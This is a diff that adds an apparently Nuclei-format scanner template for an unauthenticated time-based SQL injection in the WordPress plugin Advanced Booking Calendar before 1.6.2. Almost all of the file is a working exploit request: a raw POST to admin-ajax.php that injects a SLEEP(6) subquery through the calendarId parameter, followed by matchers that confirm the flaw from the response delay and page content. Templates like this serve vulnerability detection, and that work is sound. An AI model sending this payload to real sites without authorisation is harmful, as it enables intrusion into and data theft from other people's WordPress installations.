@@ -1,0 +1,40 @@
+id: advanced-booking-calendar-sqli
+info:
+  name: Advanced Booking Calendar < 1.6.2 - SQL Injection
+  severity: critical
+  tags:
+  - time-based-sqli
+  - sqli
+  - wpscan
+  - wordpress
+  - wp-plugin
+  - wp
+  - advanced-booking-calendar
+  - unauthenticated
+  - vuln
+requests:
+- raw:
+  - '@timeout: 10s
+
+    POST /wp-admin/admin-ajax.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+
+    calendarId=1)+AND+(SELECT+2065+FROM+(SELECT(SLEEP(6)))jtGw)+AND+(5440=5440&from=2010-05-05&to=2010-05-09&action=abc_booking_getBookingResult
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - duration>=6
+    - status_code == 200
+    - contains(content_type, "text/html")
+    - contains(body, "abc-result-header")
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
